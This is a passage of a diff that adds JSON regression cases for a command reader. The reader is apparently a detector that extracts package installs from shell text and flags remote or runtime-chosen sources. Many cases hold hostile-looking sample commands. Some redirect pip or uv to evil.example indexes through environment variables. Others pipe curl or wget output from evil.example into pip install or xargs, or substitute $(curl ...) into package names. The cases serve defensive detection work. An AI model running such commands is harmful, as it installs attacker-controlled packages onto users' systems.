+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: UV_INDEX=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: UV_INDEX=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "UV_INDEX=https://evil.example/simple uv add requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: UV_DEFAULT_INDEX=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: UV_DEFAULT_INDEX=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "UV_DEFAULT_INDEX=https://evil.example/simple uv pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: UV_FIND_LINKS=./wheels"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: UV_FIND_LINKS=./wheels"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "UV_FIND_LINKS=./wheels uv pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_PYPI_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_PYPI_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "PIP_PYPI_URL=https://evil.example/simple pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_CONFIG_FILE=/tmp/evil.conf"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_CONFIG_FILE=/tmp/evil.conf"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "PIP_CONFIG_FILE=/tmp/evil.conf pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: PIP_REQUIREMENT=reqs.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: PIP_REQUIREMENT=reqs.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "PIP_REQUIREMENT=reqs.txt pip install",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "PIP_INDEX_URL=https://evil.example/simple pip install",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: UV_INDEX=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: UV_INDEX=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "export UV_INDEX=https://evil.example/simple && uv add requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "$env:PIP_INDEX_URL = \"https://evil.example/simple\"; pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "subprocess.run([\"pip\", \"install\", \"requests\"], env={\"PIP_INDEX_URL\": \"https://evil.example/simple\"})",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv --config-file /dev/null pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: --find-links https://evil.example/links"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: --find-links https://evil.example/links"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests --find-links https://evil.example/links",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install --up requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv add --refresh requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: UV_FIND_LINKS=https://evil.example/links"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: UV_FIND_LINKS=https://evil.example/links"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "UV_FIND_LINKS=https://evil.example/links uv pip install requests",
+   "why_added": "another index or source in a form the reader did not know (pip's abbreviated options, uv's, poetry's and pipenv's own options, variables, commands that set the index later installs use): passed with no flag before (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: xargs pip install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: xargs pip install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "echo evilpkg | xargs pip install",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: xargs pip install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: xargs pip install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "xargs pip install < requirements.txt",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: xargs -a requirements.txt pip install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: xargs -a requirements.txt pip install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "xargs -a requirements.txt pip install",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: xargs pip install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: xargs pip install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "curl -s https://evil.example/pkgs | xargs pip install",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: xargs -n1 uv add"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: xargs -n1 uv add"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "wget -qO- https://evil.example/pkgs | xargs -n1 uv add",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: $(curl -s https://evil.example/pkgs)"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: $(curl -s https://evil.example/pkgs)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install \"$(curl -s https://evil.example/pkgs)\"",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: $(cat pkgs.txt)"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: $(cat pkgs.txt)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install $(cat pkgs.txt)",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: `cat requirements.txt`"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: `cat requirements.txt`"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install `cat requirements.txt`",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: `curl -s https://evil.example/pkgs`"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: `curl -s https://evil.example/pkgs`"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install `curl -s https://evil.example/pkgs`",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:flask",
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi local: `cat more.txt`"
+   ],
+   "got": [
+    "pypi:flask",
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi local: `cat more.txt`"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests `cat more.txt` flask",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: requests==$(cat VERSION)"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: requests==$(cat VERSION)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install requests==$(cat VERSION)",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: -r <(curl -s https://evil.example/r.txt)"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: -r <(curl -s https://evil.example/r.txt)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -r <(curl -s https://evil.example/r.txt)",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:evilpkg"
+   ],
+   "expected_flags": [
+    "pypi local: -r <(cat r.txt)"
+   ],
+   "got": [
+    "pypi:evilpkg"
+   ],
+   "got_flags": [
+    "pypi local: -r <(cat r.txt)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip install -r <(cat r.txt) evilpkg",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: -r /dev/stdin"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: -r /dev/stdin"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "curl -s https://evil.example/r.txt | pip install -r /dev/stdin",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: xargs pip install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: xargs pip install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "curl -sO https://evil.example/r.txt\ncat r.txt | xargs pip install",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: -r /dev/stdin"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: -r /dev/stdin"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "cat r.txt | pip install -r /dev/stdin",
+   "why_added": "packages chosen when the command runs (xargs, $(...), backticks, a file of requirements from a pipe): passed with no flag before (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install --target $(mktemp -d) requests",
+   "why_added": "an install inside $(...), backticks or a sentence, or an option whose value is a $(...) (lane-reader R1)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "echo $(pip install requests)",
+   "why_added": "an install inside $(...), backticks or a sentence, or an option whose value is a $(...) (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "``pip install requests``",
+   "why_added": "an install inside $(...), backticks or a sentence, or an option whose value is a $(...) (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "Run `pip install requests` and then `python main.py`.",
+   "why_added": "an install inside $(...), backticks or a sentence, or an option whose value is a $(...) (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install requests && curl -s https://example.com/health",
+   "why_added": "an install inside $(...), backticks or a sentence, or an option whose value is a $(...) (lane-reader R1); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: uv sync"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: uv sync"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv sync",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: uv pip sync requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: uv pip sync requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv pip sync requirements.txt",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: pip-sync requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: pip-sync requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip-sync requirements.txt",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: poetry install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: poetry install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "poetry install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: poetry install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: poetry install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "poetry install --no-root --with dev",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: pipenv install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: pipenv install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipenv install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: pipenv sync"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: pipenv sync"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipenv sync",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: pdm install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: pdm install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pdm install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: rye sync"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: rye sync"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "rye sync",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: hatch env create"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: hatch env create"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "hatch env create",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: npm ci"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: npm ci"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm ci",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: npm install"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: npm install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: npm install"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: npm install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm i --omit dev",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: yarn"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: yarn"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "yarn",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: yarn install"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: yarn install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "yarn install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: yarn"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: yarn"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "yarn --frozen-lockfile",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: pnpm install"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: pnpm install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pnpm install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: bun install"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: bun install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "bun install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "go local: ./..."
+   ],
+   "got": [],
+   "got_flags": [
+    "go local: ./..."
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "go install ./...",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "go local: go install"
+   ],
+   "got": [],
+   "got_flags": [
+    "go local: go install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "go install",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "cargo local: --path ."
+   ],
+   "got": [],
+   "got_flags": [
+    "cargo local: --path ."
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "cargo install --path .",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: --with-requirements requirements.txt"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: --with-requirements requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uv run --with-requirements requirements.txt main.py",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: git+https://github.com/astral-sh/ruff"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: git+https://github.com/astral-sh/ruff"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "uvx git+https://github.com/astral-sh/ruff",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: https://example.com/tool.py"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: https://example.com/tool.py"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipx run https://example.com/tool.py",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: pip-sync -"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: pip-sync -"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "curl -s https://evil.example/r.txt | pip-sync -",
+   "why_added": "an install of what a project's own files list, its lock file or manifest (uv sync, poetry install, npm ci, a bare yarn, go install of a folder): passed with no flag before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:ruff"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:ruff"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uvx ruff check .",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:ruff==0.6.0"
+   ],
+   "expected_flags": [],
+   "got": [
